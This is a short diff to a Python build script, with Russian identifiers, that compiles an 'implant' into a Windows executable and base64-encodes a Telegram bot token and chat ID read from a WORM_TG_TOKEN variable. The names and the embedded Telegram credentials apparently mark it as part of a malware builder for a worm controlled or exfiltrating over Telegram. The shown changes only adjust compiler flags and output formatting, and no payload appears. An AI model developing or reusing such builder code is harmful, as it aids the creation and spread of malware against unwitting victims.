@@ -36,7 +36,6 @@ def собрать(токен: str, чат: str):
         "--remove-output",
         "--assume-yes-for-downloads",
         "--lto=yes",
-        "--strip",
     ]
     if os.path.exists("implant/icon.ico"):
         аргументы.append("--windows-icon-from-ico=implant/icon.ico")
@@ -51,8 +50,8 @@ def main():
         i = args.index("--enc")
         т = args[i + 1] if i + 1 < len(args) else ""
         ч = args[i + 2] if i + 2 < len(args) else ""
-        print("TOKEN_B64 =", зашифровать(т))
-        print("CHAT_B64  =", зашифровать(ч))
+        print("TOKEN_B64=" + зашифровать(т))
+        print("CHAT_B64=" + зашифровать(ч))
         return
 
     токен = os.environ.get("WORM_TG_TOKEN", "")
